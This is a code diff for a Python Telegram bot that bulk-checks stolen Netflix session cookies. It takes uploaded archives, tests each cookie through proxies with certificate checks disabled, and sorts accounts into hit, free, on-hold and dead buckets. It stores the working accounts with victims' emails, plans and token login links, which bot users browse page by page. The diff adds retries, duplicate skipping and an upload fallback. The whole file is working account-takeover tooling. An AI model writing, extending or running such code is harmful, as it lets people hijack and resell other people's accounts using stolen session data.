@@ -1,3 +1,4 @@
+import asyncio
 import hashlib
 import html
 import json
@@ -12,16 +13,25 @@ import time
 import unicodedata
 import uuid
 import zipfile
+from concurrent.futures import ThreadPoolExecutor
 from datetime import datetime, timedelta, timezone
 
 import requests
+from requests.adapters import HTTPAdapter
 from urllib3.exceptions import InsecureRequestWarning
+from urllib3.util.retry import Retry
 
 try:
     import rarfile
     RARFILE_AVAILABLE = True
 except Exception:
     RARFILE_AVAILABLE = False
+
+try:
+    from cbgram import Client as CbClient
+    CBGRAM_AVAILABLE = True
+except Exception:
+    CBGRAM_AVAILABLE = False
 
 requests.packages.urllib3.disable_warnings(category=InsecureRequestWarning)
 
@@ -81,7 +91,6 @@ BROKEN_DIR = os.path.join(BUCKETS_DIR, "broken")
 WORK_DIR = os.path.join(MOUNT_PATH, "work")
 PROXY_FILE = os.path.join(MOUNT_PATH, "proxy.txt")
 HITS_STORE_FILE = os.path.join(HITS_DIR, "hits_store.json")
-STATE_FILE = os.path.join(MOUNT_PATH, "watcher_state.json")
 
 LOGIN_REQUIRED_COOKIES = ("NetflixId",)
 OPTIONAL_COOKIES = ("SecureNetflixId", "nfvdid", "OptanonConsent")
@@ -143,6 +152,9 @@ SPINNER_FRAMES = ("⠋", "⠙", "⠹", "⠸", "⠼", "⠴", "⠦", "⠧", "⠇",
 PULSE_FRAMES = ("✨", "⚡", "🔮", "🎬", "🚀")
 
 IO_LOCK = threading.Lock()
+STATS_LOCK = threading.Lock()
+UI_EXECUTOR = ThreadPoolExecutor(max_workers=8, thread_name_prefix="tg-ui")
+
 RUNTIME_STATS = {
     "mode": "idle",
     "current_file": "-",
@@ -158,6 +170,27 @@ RUNTIME_STATS = {
 }
 
 # ----------------------------------------------------------------------
+# Resilient HTTP Session (avoids unhandled ConnectionError)
+# ----------------------------------------------------------------------
+def _build_http_session():
+    sess = requests.Session()
+    retry = Retry(
+        total=4,
+        connect=4,
+        read=4,
+        backoff_factor=1.0,
+        status_forcelist=(408, 429, 500, 502, 503, 504),
+        allowed_methods=("GET", "POST"),
+        raise_on_status=False,
+    )
+    adapter = HTTPAdapter(max_retries=retry, pool_connections=20, pool_maxsize=20)
+    sess.mount("https://", adapter)
+    sess.mount("http://", adapter)
+    return sess
+
+HTTP_SESSION = _build_http_session()
+
+# ----------------------------------------------------------------------
 # Layout & Atomic Storage Helpers
 # ----------------------------------------------------------------------
 def ensure_layout():
@@ -170,8 +203,6 @@ def ensure_layout():
         atomic_write_bytes(PROXY_FILE, b"# ip:port or http://user:pass@ip:port\n")
     if not os.path.exists(HITS_STORE_FILE):
         atomic_write_bytes(HITS_STORE_FILE, b"{}")
-    if not os.path.exists(STATE_FILE):
-        atomic_write_bytes(STATE_FILE, b"{}")
 
 def atomic_write_bytes(path, data):
     with IO_LOCK:
@@ -197,7 +228,6 @@ def append_bucket_entry(bucket_dir, label, content):
             f.write(block)
 
 def read_hits_store_fresh():
-    """Always reads directly from disk to avoid stale in-memory cache."""
     ensure_layout()
     with IO_LOCK:
         try:
@@ -209,6 +239,24 @@ def read_hits_store_fresh():
 
 def write_hits_store_fresh(store_dict):
     atomic_write_bytes(HITS_STORE_FILE, json.dumps(store_dict, ensure_ascii=False, indent=2).encode("utf-8"))
+
+def _bump_stat(key, delta=1, bucket=None):
+    with STATS_LOCK:
+        if bucket:
+            RUNTIME_STATS["bucket_counts"][bucket] = RUNTIME_STATS["bucket_counts"].get(bucket, 0) + delta
+        else:
+            RUNTIME_STATS[key] = RUNTIME_STATS.get(key, 0) + delta
+
+def _set_stat(key, value):
+    with STATS_LOCK:
+        RUNTIME_STATS[key] = value
+
+def _snapshot_stats():
+    with STATS_LOCK:
+        return {
+            **RUNTIME_STATS,
+            "bucket_counts": dict(RUNTIME_STATS["bucket_counts"]),
+        }
 
 def get_admin_ids():
     raw = (os.environ.get("ADMIN_IDS") or "").strip()
@@ -530,7 +578,7 @@ def create_nftoken(cookies):
     headers = dict(NFTOKEN_HEADERS)
     headers["Cookie"] = f"NetflixId={nid}"
     try:
-        r = requests.get(NFTOKEN_API_URL, params=NFTOKEN_QUERY_PARAMS, headers=headers, timeout=25, verify=False)
+        r = HTTP_SESSION.get(NFTOKEN_API_URL, params=NFTOKEN_QUERY_PARAMS, headers=headers, timeout=25, verify=False)
         if r.status_code != 200:
             return None
         data = r.json()
@@ -606,7 +654,7 @@ def check_single_cookie(cookies, proxies):
     return "dead", {}, None
 
 # ----------------------------------------------------------------------
-# Single-by-Single CPM Runner (Random Order)
+# Single-by-Single CPM Runner (Random Order, No Re-Check of Stored Hits)
 # ----------------------------------------------------------------------
 def collect_cookie_tasks(target_path):
     tasks = []
@@ -636,16 +684,24 @@ def run_random_single_check(target_path, progress_cb=None):
     tasks = collect_cookie_tasks(target_path)
     total = len(tasks)
     if total == 0:
-        return {"total": 0, "hits": 0, "free": 0, "on_hold": 0, "dead": 0, "broken": 0, "cpm": 0}
+        return {"total": 0, "hits": 0, "skipped": 0, "free": 0, "on_hold": 0, "dead": 0, "broken": 0, "cpm": 0}
 
     random.shuffle(tasks)
     q = queue.Queue()
     for t in tasks:
         q.put(t)
 
+    existing_store = read_hits_store_fresh()
+    existing_fps = {v.get("cookie_fp") for v in existing_store.values() if isinstance(v, dict) and v.get("cookie_fp")}
+    existing_emails = {
+        (decode_val(((v or {}).get("info") or {}).get("email")) or "").strip().lower()
+        for v in existing_store.values()
+        if isinstance(v, dict)
+    }
+
     threads_n = get_threads()
     proxies = load_proxies()
-    counts = {"hits": 0, "free": 0, "on_hold": 0, "dead": 0, "broken": 0}
+    counts = {"hits": 0, "skipped": 0, "free": 0, "on_hold": 0, "dead": 0, "broken": 0}
     done = [0]
     start = time.time()
     lock = threading.Lock()
@@ -674,31 +730,61 @@ def run_random_single_check(target_path, progress_cb=None):
                     cpm = calc_cpm()
                     snap = dict(counts)
                     d_now = done[0]
-                RUNTIME_STATS["bucket_counts"]["broken"] += 1
+                _bump_stat("broken", bucket="broken")
+                if progress_cb:
+                    progress_cb(d_now, total, cpm, snap, task["file"])
+                continue
+
+            with lock:
+                already_known = bool(fp and fp in existing_fps)
+            if already_known:
+                with lock:
+                    counts["skipped"] += 1
+                    done[0] += 1
+                    cpm = calc_cpm()
+                    snap = dict(counts)
+                    d_now = done[0]
                 if progress_cb:
                     progress_cb(d_now, total, cpm, snap, task["file"])
                 continue
 
             status, info, nft = check_single_cookie(cookies, proxies)
+            email_key = (decode_val((info or {}).get("email")) or "").strip().lower()
+
             if status == "hit":
-                store = read_hits_store_fresh()
-                hit_id = fp or uuid.uuid4().hex[:10]
-                store[hit_id] = {
-                    "id": hit_id,
-                    "cookie_fp": fp,
-                    "cookie": netscape,
-                    "info": info,
-                    "nftoken": nft,
-                    "checked_at": datetime.now(timezone.utc).isoformat(),
-                }
-                write_hits_store_fresh(store)
                 with lock:
-                    counts["hits"] += 1
-                    done[0] += 1
-                    cpm = calc_cpm()
-                    snap = dict(counts)
-                    d_now = done[0]
-                RUNTIME_STATS["hits_added"] += 1
+                    dup_hit = (fp and fp in existing_fps) or (email_key and email_key in existing_emails)
+                    if not dup_hit:
+                        if fp:
+                            existing_fps.add(fp)
+                        if email_key:
+                            existing_emails.add(email_key)
+                if dup_hit:
+                    with lock:
+                        counts["skipped"] += 1
+                        done[0] += 1
+                        cpm = calc_cpm()
+                        snap = dict(counts)
+                        d_now = done[0]
+                else:
+                    store = read_hits_store_fresh()
+                    hit_id = fp or uuid.uuid4().hex[:10]
+                    store[hit_id] = {
+                        "id": hit_id,
+                        "cookie_fp": fp,
+                        "cookie": netscape,
+                        "info": info,
+                        "nftoken": nft,
+                        "checked_at": datetime.now(timezone.utc).isoformat(),
+                    }
+                    write_hits_store_fresh(store)
+                    with lock:
+                        counts["hits"] += 1
+                        done[0] += 1
+                        cpm = calc_cpm()
+                        snap = dict(counts)
+                        d_now = done[0]
+                    _bump_stat("hits_added")
             elif status == "free":
                 append_bucket_entry(FREE_DIR, "free", f"{info.get('email') or fp}\n{netscape}")
                 with lock:
@@ -707,7 +793,7 @@ def run_random_single_check(target_path, progress_cb=None):
                     cpm = calc_cpm()
                     snap = dict(counts)
                     d_now = done[0]
-                RUNTIME_STATS["bucket_counts"]["free"] += 1
+                _bump_stat("free", bucket="free")
             elif status == "on_hold":
                 append_bucket_entry(HOLD_DIR, "on_hold", f"{info.get('email') or fp}\n{netscape}")
                 with lock:
@@ -716,7 +802,7 @@ def run_random_single_check(target_path, progress_cb=None):
                     cpm = calc_cpm()
                     snap = dict(counts)
                     d_now = done[0]
-                RUNTIME_STATS["bucket_counts"]["on_hold"] += 1
+                _bump_stat("on_hold", bucket="on_hold")
             else:
                 append_bucket_entry(DEAD_DIR, "dead", f"{info.get('email') or fp}\n{netscape}")
                 with lock:
@@ -725,9 +811,9 @@ def run_random_single_check(target_path, progress_cb=None):
                     cpm = calc_cpm()
                     snap = dict(counts)
                     d_now = done[0]
-                RUNTIME_STATS["bucket_counts"]["dead"] += 1
+                _bump_stat("dead", bucket="dead")
 
-            RUNTIME_STATS["last_cpm"] = cpm
+            _set_stat("last_cpm", cpm)
             if progress_cb:
                 progress_cb(d_now, total, cpm, snap, task["file"])
 
@@ -738,7 +824,7 @@ def run_random_single_check(target_path, progress_cb=None):
         w.join()
 
     final_cpm = calc_cpm()
-    RUNTIME_STATS["last_cpm"] = final_cpm
+    _set_stat("last_cpm", final_cpm)
     return {"total": total, **counts, "cpm": final_cpm}
 
 # ----------------------------------------------------------------------
@@ -772,33 +858,34 @@ def mount_watcher_loop(bot_token):
             random.shuffle(files)
             for src_file in files:
                 fname = os.path.basename(src_file)
-                RUNTIME_STATS["mode"] = "checking_inbox"
-                RUNTIME_STATS["current_file"] = fname
+                _set_stat("mode", "checking_inbox")
+                _set_stat("current_file", fname)
                 work_sub = os.path.join(WORK_DIR, f"job_{uuid.uuid4().hex[:8]}")
                 os.makedirs(work_sub, exist_ok=True)
                 try:
                     extracted_target = extract_archive_if_needed(src_file, work_sub)
                     res = run_random_single_check(extracted_target)
-                    RUNTIME_STATS["files_processed"] += 1
+                    _bump_stat("files_processed")
                     _cleanup_path(src_file)
                     _cleanup_path(work_sub)
-                    RUNTIME_STATS["files_removed"] += 1
+                    _bump_stat("files_removed")
                     gid = get_group_chat_id()
                     if bot_token and gid and res["total"] > 0:
                         tg_send(
                             bot_token, gid,
                             f"🧹 <b>Mount Check Done &amp; Cleaned</b>\n"
                             f"• File: <code>{html.escape(fname)}</code>\n"
-                            f"• Hits: <code>{res['hits']}</code> | Free: <code>{res['free']}</code> | "
-                            f"Hold: <code>{res['on_hold']}</code> | Dead: <code>{res['dead']}</code> | CPM: <code>{res['cpm']}</code>",
+                            f"• Hits: <code>{res['hits']}</code> | Skip: <code>{res['skipped']}</code> | "
+                            f"Free: <code>{res['free']}</code> | Hold: <code>{res['on_hold']}</code> | "
+                            f"Dead: <code>{res['dead']}</code> | CPM: <code>{res['cpm']}</code>",
                         )
                 except Exception as exc:
                     append_bucket_entry(BROKEN_DIR, "archive_err", f"{fname}: {exc}")
                     _cleanup_path(src_file)
                     _cleanup_path(work_sub)
-            RUNTIME_STATS["mode"] = "idle"
-            RUNTIME_STATS["current_file"] = "-"
-            RUNTIME_STATS["last_scan"] = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
+            _set_stat("mode", "idle")
+            _set_stat("current_file", "-")
+            _set_stat("last_scan", datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC"))
         except Exception:
             pass
         time.sleep(interval)
@@ -822,11 +909,11 @@ def background_hits_rechecker_loop():
                 cookies = cookies_dict_from_netscape(rec.get("cookie", ""))
                 if not has_required_cookies(cookies):
                     store.pop(hid, None)
-                    RUNTIME_STATS["hits_removed"] += 1
+                    _bump_stat("hits_removed")
                     updated = True
                     continue
                 status, info, nft = check_single_cookie(cookies, proxies)
-                RUNTIME_STATS["hits_rechecked"] += 1
+                _bump_stat("hits_rechecked")
                 if status == "hit":
                     rec["info"] = {**(rec.get("info") or {}), **info}
                     if nft:
@@ -837,27 +924,27 @@ def background_hits_rechecker_loop():
                 elif status == "on_hold":
                     append_bucket_entry(HOLD_DIR, "recheck_hold", rec.get("cookie", ""))
                     store.pop(hid, None)
-                    RUNTIME_STATS["hits_removed"] += 1
+                    _bump_stat("hits_removed")
                     updated = True
                 elif status == "free":
                     append_bucket_entry(FREE_DIR, "recheck_free", rec.get("cookie", ""))
                     store.pop(hid, None)
-                    RUNTIME_STATS["hits_removed"] += 1
+                    _bump_stat("hits_removed")
                     updated = True
                 else:
                     append_bucket_entry(DEAD_DIR, "recheck_dead", rec.get("cookie", ""))
                     store.pop(hid, None)
-                    RUNTIME_STATS["hits_removed"] += 1
+                    _bump_stat("hits_removed")
                     updated = True
                 time.sleep(random.uniform(0.2, 0.5))
             if updated:
                 write_hits_store_fresh(store)
-            RUNTIME_STATS["last_recheck"] = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
+            _set_stat("last_recheck", datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC"))
         except Exception:
             pass
 
 # ----------------------------------------------------------------------
-# Telegram Bot UI (Zero-Cache Disk Reads, Animated Progress, Personal Greeting)
+# Telegram Bot API + cbgram Upload Fallback
 # ----------------------------------------------------------------------
 def _esc(s):
     return str(s or "").replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
@@ -871,10 +958,16 @@ def _user_greeting_name(from_obj):
 
 def tg_api(token, method, payload=None, timeout=35):
     try:
-        r = requests.post(f"https://api.telegram.org/bot{token}/{method}", json=payload or {}, timeout=timeout)
+        r = HTTP_SESSION.post(f"https://api.telegram.org/bot{token}/{method}", json=payload or {}, timeout=timeout)
         return r.json()
     except Exception:
         return {"ok": False}
+
+def tg_answer_cb(token, cq_id, text="", show_alert=False):
+    payload = {"callback_query_id": cq_id, "cache_time": 0, "show_alert": show_alert}
+    if text:
+        payload["text"] = text[:190]
+    tg_api(token, "answerCallbackQuery", payload, timeout=15)
 
 def tg_send(token, chat_id, text, reply_markup=None):
     p = {"chat_id": chat_id, "text": text[:4000], "parse_mode": "HTML", "disable_web_page_preview": True}
@@ -886,20 +979,79 @@ def tg_edit(token, chat_id, msg_id, text, reply_markup=None):
     p = {"chat_id": chat_id, "message_id": msg_id, "text": text[:4000], "parse_mode": "HTML", "disable_web_page_preview": True}
     if reply_markup:
         p["reply_markup"] = reply_markup
-    return tg_api(token, "editMessageText", p)
+    res = tg_api(token, "editMessageText", p)
+    if not res.get("ok"):
+        desc = str(res.get("description") or "").lower()
+        if "message is not modified" in desc:
+            return {"ok": True}
+    return res
+
+def _cbgram_creds():
+    api_id_raw = (os.environ.get("TG_API_ID") or os.environ.get("API_ID") or "").strip()
+    api_hash = (os.environ.get("TG_API_HASH") or os.environ.get("API_HASH") or "").strip()
+    token = (os.environ.get("BOT_TOKEN") or "").strip()
+    if not (CBGRAM_AVAILABLE and api_id_raw.isdigit() and api_hash and token):
+        return None
+    return int(api_id_raw), api_hash, token
+
+async def _upload_via_cbgram(chat_id, file_path, caption=""):
+    creds = _cbgram_creds()
+    if not creds or not os.path.isfile(file_path):
+        return False
+    api_id, api_hash, bot_token = creds
+    session_path = os.path.join(WORK_DIR, "cbgram_uploader")
+    for attempt in range(1, 4):
+        client = CbClient(session_path, api_id=api_id, api_hash=api_hash, bot_token=bot_token, workdir=WORK_DIR)
+        try:
+            async with client:
+                await client.send_document(chat_id=chat_id, document=file_path, caption=caption[:1024])
+            return True
+        except Exception:
+            await asyncio.sleep(1.5 * attempt)
+    return False
+
+def tg_send_document_safe(token, chat_id, file_path, caption=""):
+    if _cbgram_creds():
+        try:
+            loop = asyncio.new_event_loop()
+            ok = loop.run_until_complete(_upload_via_cbgram(chat_id, file_path, caption))
+            loop.close()
+            if ok:
+                return {"ok": True}
+        except Exception:
+            pass
+    try:
+        with open(file_path, "rb") as fh:
+            r = HTTP_SESSION.post(
+                f"https://api.telegram.org/bot{token}/sendDocument",
+                data={"chat_id": str(chat_id), "caption": caption[:1024]},
+                files={"document": (os.path.basename(file_path), fh)},
+                timeout=(15, 120),
+            )
+        return r.json()
+    except Exception as exc:
+        return {"ok": False, "error": str(exc)}
+
+# ----------------------------------------------------------------------
+# Zero-Cache UI Builders (Short, Safe callback_data <= 64 bytes)
+# ----------------------------------------------------------------------
+def _ordered_hit_ids(store=None):
+    data = store if store is not None else read_hits_store_fresh()
+    return sorted(data.keys())
 
 def build_welcome_text(from_obj):
     name = _esc(_user_greeting_name(from_obj))
     store = read_hits_store_fresh()
+    stats = _snapshot_stats()
     pulse = random.choice(PULSE_FRAMES)
     return (
         f"{pulse} <b>Welcome, {name}!</b> {pulse}\n"
         "━━━━━━━━━━━━━━━━━━━━━━\n"
         f"💾 <b>Hits Stored:</b> <code>{len(store)}</code>\n"
-        f"⚡ <b>Last CPM:</b> <code>{RUNTIME_STATS['last_cpm']}</code> | <b>Mode:</b> <code>{_esc(RUNTIME_STATS['mode'])}</code>\n"
+        f"⚡ <b>Last CPM:</b> <code>{stats['last_cpm']}</code> | <b>Mode:</b> <code>{_esc(stats['mode'])}</code>\n"
         f"🗂️ <b>Mount:</b> <code>{_esc(MOUNT_PATH)}</code>\n"
-        f"🔄 <b>Last Scan:</b> <code>{_esc(RUNTIME_STATS['last_scan'])}</code>\n"
-        f"🩺 <b>Last Hit Recheck:</b> <code>{_esc(RUNTIME_STATS['last_recheck'])}</code>\n"
+        f"🔄 <b>Last Scan:</b> <code>{_esc(stats['last_scan'])}</code>\n"
+        f"🩺 <b>Last Hit Recheck:</b> <code>{_esc(stats['last_recheck'])}</code>\n"
         "━━━━━━━━━━━━━━━━━━━━━━\n"
         "Tap <b>Accounts</b> below to browse stored hits (10/page)."
     )
@@ -907,14 +1059,14 @@ def build_welcome_text(from_obj):
 def build_welcome_kb(user_id):
     rows = [
         [
-            {"text": "🎬 Accounts (10/page)", "callback_data": f"hits:0:{uuid.uuid4().hex[:6]}"},
-            {"text": "🔄 Refresh", "callback_data": f"home:{uuid.uuid4().hex[:6]}"},
+            {"text": "🎬 Accounts (10/page)", "callback_data": "p:0"},
+            {"text": "🔄 Refresh", "callback_data": "home"},
         ]
     ]
     if is_admin(user_id):
         rows.append([
-            {"text": "📊 Mount Stats", "callback_data": f"stats:{uuid.uuid4().hex[:6]}"},
-            {"text": "🧹 Clear Hits", "callback_data": f"clear:{uuid.uuid4().hex[:6]}"},
+            {"text": "📊 Mount Stats", "callback_data": "stats"},
+            {"text": "🧹 Clear Hits", "callback_data": "clear"},
         ])
     return {"inline_keyboard": rows}
 
@@ -926,21 +1078,21 @@ def build_hits_kb(hit_ids, page=0, page_size=10):
     chunk = hit_ids[start:start + page_size]
     store = read_hits_store_fresh()
     rows = []
-    for idx, hid in enumerate(chunk, start=start + 1):
+    for offset, hid in enumerate(chunk):
+        idx = start + offset
         info = (store.get(hid) or {}).get("info") or {}
         country = info.get("countryOfSignup") or "??"
         _, plan_lbl = derive_plan(info, True)
         email = info.get("email") or hid
-        nonce = uuid.uuid4().hex[:4]
-        rows.append([{"text": f"{idx}. 🌍 {country} | 💎 {plan_lbl} | {email[:20]}", "callback_data": f"view:{hid}:{page}:{nonce}"}])
+        rows.append([{"text": f"{idx + 1}. 🌍 {country} | 💎 {plan_lbl} | {email[:20]}", "callback_data": f"h:{idx}:{page}"}])
     nav = []
     if page > 0:
-        nav.append({"text": "⬅️ Previous", "callback_data": f"hits:{page - 1}:{uuid.uuid4().hex[:4]}"})
+        nav.append({"text": "⬅️ Previous", "callback_data": f"p:{page - 1}"})
     if start + page_size < total:
-        nav.append({"text": "Next ➡️", "callback_data": f"hits:{page + 1}:{uuid.uuid4().hex[:4]}"})
+        nav.append({"text": "Next ➡️", "callback_data": f"p:{page + 1}"})
     if nav:
         rows.append(nav)
-    rows.append([{"text": "🏠 Home", "callback_data": f"home:{uuid.uuid4().hex[:4]}"}])
+    rows.append([{"text": "🏠 Home", "callback_data": "home"}])
     return {"inline_keyboard": rows}
 
 def build_account_card(rec, return_page=0):
@@ -971,10 +1123,20 @@ def build_account_card(rec, return_page=0):
             {"text": "📺 TV", "url": f"https://www.netflix.com/tv8?nftoken={tok}"},
         ])
     btns.append([
-        {"text": "⬅️ Back to Accounts", "callback_data": f"hits:{return_page}:{uuid.uuid4().hex[:4]}"},
-        {"text": "🏠 Home", "callback_data": f"home:{uuid.uuid4().hex[:4]}"},
+        {"text": "⬅️ Back to Accounts", "callback_data": f"p:{return_page}"},
+        {"text": "🏠 Home", "callback_data": "home"},
     ])
     return "\n".join(lines), {"inline_keyboard": btns}
+
+def _stats_text():
+    s = _snapshot_stats()
+    bc = s["bucket_counts"]
+    return (
+        "📊 <b>Mount Stats</b>\n"
+        f"• Processed/Removed: <code>{s['files_processed']}/{s['files_removed']}</code>\n"
+        f"• Hits Added/Rechecked/Removed: <code>{s['hits_added']}/{s['hits_rechecked']}/{s['hits_removed']}</code>\n"
+        f"• Free/Hold/Dead/Broken: <code>{bc['free']}/{bc['on_hold']}/{bc['dead']}/{bc['broken']}</code>"
+    )
 
 def animate_check_to_inbox(token, chat_id, msg_id, local_path, fname):
     tick = [0]
@@ -994,8 +1156,8 @@ def animate_check_to_inbox(token, chat_id, msg_id, local_path, fname):
             f"{frame} <b>Single-by-Single Random Checking</b>\n"
             f"<code>[{bar}] {pct}%</code> ({done}/{total})\n"
             f"⚡ <b>CPM:</b> <code>{cpm}</code> | 📄 <code>{_esc(cur_file)}</code>\n"
-            f"✅ Hits: <code>{counts['hits']}</code> | 🆓 Free: <code>{counts['free']}</code> | "
-            f"⏸️ Hold: <code>{counts['on_hold']}</code> | 💀 Dead: <code>{counts['dead']}</code>",
+            f"✅ Hits: <code>{counts['hits']}</code> | ⏭️ Skip: <code>{counts['skipped']}</code> | "
+            f"🆓 Free: <code>{counts['free']}</code> | 💀 Dead: <code>{counts['dead']}</code>",
         )
 
     work_sub = os.path.join(WORK_DIR, f"tg_{uuid.uuid4().hex[:8]}")
@@ -1006,13 +1168,127 @@ def animate_check_to_inbox(token, chat_id, msg_id, local_path, fname):
             token, chat_id, msg_id,
             f"🎉 <b>Check Complete!</b> (<code>{_esc(fname)}</code>)\n"
             f"• Total: <code>{res['total']}</code> | ⚡ CPM: <code>{res['cpm']}</code>\n"
-            f"• ✅ Hits: <code>{res['hits']}</code> | 🆓 Free: <code>{res['free']}</code> | "
-            f"⏸️ Hold: <code>{res['on_hold']}</code> | 💀 Dead: <code>{res['dead']}</code>",
-            reply_markup={"inline_keyboard": [[{"text": "🎬 View Stored Accounts", "callback_data": f"hits:0:{uuid.uuid4().hex[:4]}"}]]},
+            f"• ✅ Hits: <code>{res['hits']}</code> | ⏭️ Skip: <code>{res['skipped']}</code> | "
+            f"🆓 Free: <code>{res['free']}</code> | ⏸️ Hold: <code>{res['on_hold']}</code> | 💀 Dead: <code>{res['dead']}</code>",
+            reply_markup={"inline_keyboard": [[{"text": "🎬 View Stored Accounts", "callback_data": "p:0"}]]},
         )
     finally:
         _cleanup_path(local_path)
         _cleanup_path(work_sub)
+
+def _process_callback_query(token, cq):
+    cq_id = cq.get("id")
+    if not cq_id:
+        return
+    frm = cq.get("from") or {}
+    uid = frm.get("id")
+    msg = cq.get("message") or {}
+    chat_id = (msg.get("chat") or {}).get("id")
+    mid = msg.get("message_id")
+    data = (cq.get("data") or "").strip()
+
+    # Always acknowledge immediately so Telegram never leaves buttons spinning
+    tg_answer_cb(token, cq_id)
+    if not chat_id or not mid:
+        return
+
+    try:
+        if data == "home":
+            tg_edit(token, chat_id, mid, build_welcome_text(frm), reply_markup=build_welcome_kb(uid))
+        elif data.startswith("p:"):
+            raw_page = data.split(":", 1)[1]
+            page = int(raw_page) if raw_page.isdigit() else 0
+            store = read_hits_store_fresh()
+            ids = _ordered_hit_ids(store)
+            if not ids:
+                tg_edit(token, chat_id, mid, "📭 No hits stored in mount yet.", reply_markup=build_welcome_kb(uid))
+                return
+            pages = (len(ids) - 1) // 10 + 1
+            page = max(0, min(page, pages - 1))
+            tg_edit(
+                token, chat_id, mid,
+                f"🎬 <b>Stored Hits ({len(ids)}) — Page {page + 1}/{pages}</b>",
+                reply_markup=build_hits_kb(ids, page, 10),
+            )
+        elif data.startswith("h:"):
+            parts = data.split(":")
+            idx = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else -1
+            ret_page = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else 0
+            store = read_hits_store_fresh()
+            ids = _ordered_hit_ids(store)
+            if idx < 0 or idx >= len(ids):
+                tg_edit(token, chat_id, mid, "⚠️ Account list changed. Tap Accounts to refresh.", reply_markup=build_welcome_kb(uid))
+                return
+            rec = store.get(ids[idx])
+            if not rec:
+                tg_edit(token, chat_id, mid, "⚠️ Account no longer in mount store.", reply_markup=build_welcome_kb(uid))
+                return
+            txt, kb = build_account_card(rec, return_page=ret_page)
+            tg_edit(token, chat_id, mid, txt, reply_markup=kb)
+        elif data == "stats":
+            if not is_admin(uid):
+                tg_answer_cb(token, cq_id, "Admin only", show_alert=True)
+                return
+            tg_edit(token, chat_id, mid, _stats_text(), reply_markup=build_welcome_kb(uid))
+        elif data == "clear":
+            if not is_admin(uid):
+                tg_answer_cb(token, cq_id, "Admin only", show_alert=True)
+                return
+            write_hits_store_fresh({})
+            tg_edit(token, chat_id, mid, "🧹 Mount hits store cleared.", reply_markup=build_welcome_kb(uid))
+    except Exception:
+        tg_send(token, chat_id, "⚠️ Action failed temporarily. Try /start or /hits.")
+
+def _process_message(token, msg):
+    chat_id = (msg.get("chat") or {}).get("id")
+    if not chat_id:
+        return
+    frm = msg.get("from") or {}
+    uid = frm.get("id")
+    text = (msg.get("text") or "").strip()
+
+    if text.startswith("/start"):
+        tg_send(token, chat_id, build_welcome_text(frm), reply_markup=build_welcome_kb(uid))
+    elif text.startswith("/hits"):
+        store = read_hits_store_fresh()
+        ids = _ordered_hit_ids(store)
+        if not ids:
+            tg_send(token, chat_id, "📭 No hits stored in mount yet.", reply_markup=build_welcome_kb(uid))
+        else:
+            pages = (len(ids) - 1) // 10 + 1
+            tg_send(
+                token, chat_id,
+                f"🎬 <b>Stored Hits ({len(ids)}) — Page 1/{pages}</b>",
+                reply_markup=build_hits_kb(ids, 0, 10),
+            )
+    elif text.startswith("/stats"):
+        if not is_admin(uid):
+            tg_send(token, chat_id, "⛔ Admin only.")
+            return
+        tg_send(token, chat_id, _stats_text(), reply_markup=build_welcome_kb(uid))
+    elif "document" in msg:
+        doc = msg["document"]
+        fname = doc.get("file_name") or "upload.txt"
+        if not fname.lower().endswith((".txt", ".json", ".zip", ".rar")):
+            tg_send(token, chat_id, "⚠️ Send .txt, .json, .zip, or .rar.")
+            return
+        finfo = tg_api(token, "getFile", {"file_id": doc["file_id"]})
+        fpath = (finfo.get("result") or {}).get("file_path")
+        if not fpath:
+            tg_send(token, chat_id, "❌ Download failed.")
+            return
+        try:
+            dl = HTTP_SESSION.get(f"https://api.telegram.org/file/bot{token}/{fpath}", timeout=(15, 90))
+            dl.raise_for_status()
+        except Exception:
+            tg_send(token, chat_id, "❌ Network error while downloading file.")
+            return
+        inbox_dest = os.path.join(INBOX_DIR, f"{uuid.uuid4().hex[:8]}_{os.path.basename(fname)}")
+        atomic_write_bytes(inbox_dest, dl.content)
+        m = tg_send(token, chat_id, f"{random.choice(SPINNER_FRAMES)} <b>Queued</b> <code>{_esc(fname)}</code>...")
+        mid = (m.get("result") or {}).get("message_id")
+        if mid:
+            threading.Thread(target=animate_check_to_inbox, args=(token, chat_id, mid, inbox_dest, fname), daemon=True).start()
 
 def register_commands(token):
     tg_api(token, "setMyCommands", {
@@ -1032,121 +1308,16 @@ def run_bot(token):
     offset = 0
     print(f"Render Mount UI active at {MOUNT_PATH} | threads={get_threads()}")
     while True:
-        res = tg_api(token, "getUpdates", {"offset": offset, "timeout": 30})
+        res = tg_api(token, "getUpdates", {"offset": offset, "timeout": 30, "allowed_updates": ["message", "callback_query"]}, timeout=45)
         if not res.get("ok"):
             time.sleep(2)
             continue
         for upd in res.get("result") or []:
             offset = upd["update_id"] + 1
             if "message" in upd:
-                msg = upd["message"]
-                chat_id = msg["chat"]["id"]
-                frm = msg.get("from") or {}
-                uid = frm.get("id")
-                text = (msg.get("text") or "").strip()
-
-                if text.startswith("/start"):
-                    tg_send(token, chat_id, build_welcome_text(frm), reply_markup=build_welcome_kb(uid))
-                elif text.startswith("/hits"):
-                    store = read_hits_store_fresh()
-                    ids = list(store.keys())
-                    if not ids:
-                        tg_send(token, chat_id, "📭 No hits stored in mount yet.", reply_markup=build_welcome_kb(uid))
-                    else:
-                        pages = (len(ids) - 1) // 10 + 1
-                        tg_send(
-                            token, chat_id,
-                            f"🎬 <b>Stored Hits ({len(ids)}) — Page 1/{pages}</b>",
-                            reply_markup=build_hits_kb(ids, 0, 10),
-                        )
-                elif text.startswith("/stats"):
-                    if not is_admin(uid):
-                        tg_send(token, chat_id, "⛔ Admin only.")
-                        continue
-                    bc = RUNTIME_STATS["bucket_counts"]
-                    tg_send(
-                        token, chat_id,
-                        f"📊 <b>Mount Stats</b>\n"
-                        f"• Files Processed/Removed: <code>{RUNTIME_STATS['files_processed']}/{RUNTIME_STATS['files_removed']}</code>\n"
-                        f"• Hits Added/Rechecked/Removed: <code>{RUNTIME_STATS['hits_added']}/{RUNTIME_STATS['hits_rechecked']}/{RUNTIME_STATS['hits_removed']}</code>\n"
-                        f"• Buckets Free/Hold/Dead/Broken: <code>{bc['free']}/{bc['on_hold']}/{bc['dead']}/{bc['broken']}</code>",
-                    )
-                elif "document" in msg:
-                    doc = msg["document"]
-                    fname = doc.get("file_name") or "upload.txt"
